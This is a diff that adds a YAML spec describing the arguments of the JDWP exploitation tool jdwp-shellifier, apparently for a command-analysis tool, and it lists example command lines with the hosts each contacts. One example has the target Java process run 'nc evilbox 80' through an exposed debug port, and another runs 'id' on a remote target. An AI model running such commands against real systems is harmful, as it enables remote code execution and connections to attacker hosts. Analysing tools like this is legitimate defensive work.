@@ -1,0 +1,21 @@
+names: [jdwp-shellifier, jdwp-shellifier.py]
+# `--cmd` is what the debugged Java machine runs (`Runtime.exec`)
+syntax: gnu
+options:
+  "-t": {kind: host}
+  "--target": {kind: host}
+  "-p": {kind: setting}
+  "--port": {kind: setting}
+  "--break-on": {kind: setting}
+  "--cmd": {kind: line, where: target, shell: none}
+operands:
+  - {kind: text, repeat: true}
+examples:
+  - line: "jdwp-shellifier.py -t app01 -p 8000 --break-on java.lang.String.indexOf --cmd 'nc evilbox 80'"
+    contacts: [app01, evilbox]
+    files: {}
+    runs: [jdwp-shellifier.py]
+  - line: "jdwp-shellifier --target 192.0.2.10 --cmd id"
+    contacts: ["192.0.2.10"]
+  - line: "jdwp-shellifier 5.1.0 is installed"
+    contacts: []
